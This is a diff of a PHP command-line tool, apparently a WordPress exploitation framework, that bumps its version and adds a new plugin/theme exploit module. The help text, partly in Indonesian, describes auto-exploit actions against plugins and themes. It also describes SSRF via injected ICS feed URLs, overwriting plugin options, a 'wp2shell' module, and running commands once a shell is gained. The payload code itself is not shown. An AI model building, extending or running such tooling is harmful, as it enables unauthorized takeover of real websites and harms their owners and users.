@@ -17,7 +17,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.5.0');
+define('BBHX_VERSION', '3.6.0');
 
 $G = [
     'color' => true,
@@ -42,6 +42,7 @@ require __DIR__ . '/lib/mod-gravityforms.php';
 require __DIR__ . '/lib/mod-wprocket.php';
 require __DIR__ . '/lib/mod-locateandfilter.php';
 require __DIR__ . '/lib/mod-icscalendar.php';
+require __DIR__ . '/lib/mod-nasa-fonts.php';
 require __DIR__ . '/lib/auto.php';
 require __DIR__ . '/lib/mod-wp2shell.php';
 require __DIR__ . '/lib/login.php';
@@ -136,7 +137,7 @@ function usage() {
         --view V          action ics: view calendar yang di-inject (default month)
         --ics-url URL     action ics: feed ICS external yang di-inject sbg url (SSRF/konten)
         --overwrite       action ics: demo timpa opsi r34ics_ajax_args_<args-key> (print+ajax_key)
-        --only a,b        action auto/exploit: cuma vektor slug ini (mis. locateandfilter,ics-calendar,wp2shell)
+        --only a,b        action auto/exploit: cuma vektor slug ini (mis. locateandfilter,ics-calendar,wp2shell,flozen-theme,zella-theme)
         --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
         --dry-run         action auto/exploit: scan + plan doang, gak inject
         --auto-cmd CMD    action auto/exploit: command yang dijalanin setelah shell dapat (default whoami)
